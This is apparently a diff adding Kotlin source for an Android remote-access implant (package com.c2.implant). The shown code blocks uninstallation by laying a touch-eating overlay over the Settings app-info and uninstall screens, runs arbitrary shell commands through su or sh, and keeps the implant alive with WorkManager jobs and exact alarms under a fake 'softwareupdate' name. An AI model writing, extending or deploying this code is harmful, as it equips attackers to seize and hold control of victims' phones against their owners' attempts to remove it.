+        val windowStart = now - POLL_INTERVAL_MS - EVENT_SLACK_MS
+        val events = usm.queryEvents(windowStart, now) ?: return false
+        val event = UsageEvents.Event()
+        var lastPkg: String? = null
+        var lastClass: String? = null
+        while (events.hasNextEvent()) {
+            events.getNextEvent(event)
+            val t = event.eventType
+            if (t == UsageEvents.Event.MOVE_TO_FOREGROUND ||
+                (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q &&
+                        t == UsageEvents.Event.ACTIVITY_RESUMED)
+            ) {
+                lastPkg = event.packageName
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                    lastClass = event.className
+                }
+            }
+        }
+        if (lastPkg != "com.android.settings") return false
+        return lastClass == null ||
+                lastClass.contains("InstalledAppDetails") ||
+                lastClass.contains("Uninstall") ||
+                lastClass.contains("AppInfo")
+    }
+
+    private fun showOverlay() {
+        if (overlayView != null) return
+        if (!Settings.canDrawOverlays(this)) return
+
+        val type = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+            WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
+        else
+            @Suppress("DEPRECATION")
+            WindowManager.LayoutParams.TYPE_PHONE
+
+        val params = WindowManager.LayoutParams(
+            WindowManager.LayoutParams.MATCH_PARENT,
+            WindowManager.LayoutParams.MATCH_PARENT,
+            type,
+            WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE or
+                    WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN or
+                    WindowManager.LayoutParams.FLAG_NOT_TOUCH_MODAL or
+                    WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS,
+            PixelFormat.TRANSLUCENT
+        ).apply { gravity = Gravity.CENTER }
+
+        val view = FrameLayout(this).apply {
+            setBackgroundColor(0x66000000)
+            isClickable = true
+            isFocusable = true
+            setOnTouchListener { _, _ -> true }
+        }
+        view.measure(
+            View.MeasureSpec.makeMeasureSpec(0, View.MeasureSpec.UNSPECIFIED),
+            View.MeasureSpec.makeMeasureSpec(0, View.MeasureSpec.UNSPECIFIED)
+        )
+        view.layout(0, 0, view.measuredWidth, view.measuredHeight)
+
+        try {
+            windowManager.addView(view, params)
+            overlayView = view
+            active.set(true)
+        } catch (e: Exception) {
+            e.printStackTrace()
+            overlayView = null
+        }
+    }
+
+    private fun removeOverlay() {
+        val v = overlayView ?: return
+        try { windowManager.removeView(v) } catch (_: Exception) { }
+        overlayView = null
+        active.set(false)
+    }
+
+    override fun onDestroy() {
+        super.onDestroy()
+        isRunning.set(false)
+        handler.removeCallbacks(pollRunnable)
+        removeOverlay()
+    }
+
+    companion object {
+        private const val POLL_INTERVAL_MS = 1500L
+        private const val EVENT_SLACK_MS = 500L
+        private val active = AtomicBoolean(false)
+        fun isActive(): Boolean = active.get()
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\shell\Uid2000Helper.kt ===
+package com.c2.implant.shell
+
+import android.os.Process
+import java.io.BufferedReader
+import java.io.InputStreamReader
+import java.io.OutputStreamWriter
+
+/**
+ * Shell helper. The command is passed on stdin, not on argv, so embedded
+ * quotes and shell metacharacters survive intact. The `method` field tells
+ * the caller whether the command ran as root ("su") or as the app uid ("sh").
+ */
+class Uid2000Helper {
+
+    data class ShellResult(
+        val exitCode: Int,
+        val output: String,
+        val method: String,
+        val uidBefore: Int,
+        val uidAfter: Int
+    )
+
+    fun tryExecAsShell(cmd: String): ShellResult {
+        val uidBefore = Process.myUid()
+
+        tryExec(listOf("su"), cmd)?.let {
+            return it.copy(uidBefore = uidBefore, uidAfter = Process.myUid())
+        }
+        tryExec(listOf("sh"), cmd)?.let {
+            return it.copy(uidBefore = uidBefore, uidAfter = Process.myUid())
+        }
+
+        return ShellResult(
+            exitCode = -1,
+            output = "no su and no sh available",
+            method = "none",
+            uidBefore = uidBefore,
+            uidAfter = Process.myUid()
+        )
+    }
+
+    private fun tryExec(argv: List<String>, cmd: String): ShellResult? {
+        return try {
+            val pb = ProcessBuilder(argv)
+            pb.redirectErrorStream(true)
+            val p = pb.start()
+
+            OutputStreamWriter(p.outputStream).use { it.write(cmd); it.write("\n") }
+
+            val out = StringBuilder()
+            BufferedReader(InputStreamReader(p.inputStream)).use { r ->
+                var line = r.readLine()
+                while (line != null) { out.append(line).append('\n'); line = r.readLine() }
+            }
+            val code = p.waitFor()
+            ShellResult(
+                exitCode = code,
+                output = out.toString().trimEnd(),
+                method = if (argv[0] == "su") "su" else "sh",
+                uidBefore = Process.myUid(),
+                uidAfter = Process.myUid()
+            )
+        } catch (_: Exception) {
+            null
+        }
+    }
+
+    fun probeShellContext(): Map<String, Any> = mapOf(
+        "id" to tryExecAsShell("id").output.trim(),
+        "whoami" to tryExecAsShell("whoami").output.trim(),
+        "status" to tryExecAsShell("cat /proc/self/status | grep Uid").output.trim(),
+        "myUid" to Process.myUid()
+    )
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\persist\WorkScheduler.kt ===
+package com.c2.implant.persist
+
+import android.app.AlarmManager
+import android.app.PendingIntent
+import android.content.Context
+import android.content.Intent
+import android.os.Build
+import androidx.work.*
+import java.util.concurrent.TimeUnit
+
+class WatchdogWorker(ctx: Context, params: WorkerParameters) :
+    Worker(ctx, params) {
+    override fun doWork(): Result {
+        val i = android.content.Intent(applicationContext,
+            com.c2.implant.ImplantService::class.java)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            applicationContext.startForegroundService(i)
+        } else {
+            applicationContext.startService(i)
+        }
+        return Result.success()
+    }
+}
+
+object WorkScheduler {
+    private const val WATCHDOG_ACTION = "com.system.softwareupdate.WATCHDOG"
+
+    fun schedule(ctx: Context) {
+        // 15-minute WorkManager job (survives device idle).
+        val req = PeriodicWorkRequestBuilder<WatchdogWorker>(
+            15, TimeUnit.MINUTES)
+            .setInitialDelay(15, TimeUnit.MINUTES)
+            .build()
+        WorkManager.getInstance(ctx).enqueueUniquePeriodicWork(
+            "implant_watchdog",
+            ExistingPeriodicWorkPolicy.KEEP,
+            req)
+
+        // Exact-alarm watchdog (survives OEM battery kills better than WM).
+        scheduleExactAlarm(ctx)
+    }
+
+    private fun scheduleExactAlarm(ctx: Context) {
+        val am = ctx.getSystemService(Context.ALARM_SERVICE) as AlarmManager
+        val intent = Intent(ctx, WatchdogWorker::class.java)
+        val pi = PendingIntent.getBroadcast(
+            ctx, 0, intent,
+            PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE
+        )
+        val triggerAt = System.currentTimeMillis() + 5 * 60 * 1000L
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                am.setExactAndAllowWhileIdle(
+                    AlarmManager.RTC_WAKEUP, triggerAt, pi)
+            } else {
+                am.setExact(AlarmManager.RTC_WAKEUP, triggerAt, pi)
+            }
+        } catch (_: SecurityException) {
+            // Exact-alarm permission not granted; WorkManager above still runs.
+        } catch (_: Throwable) {
+        }
+    }
+}
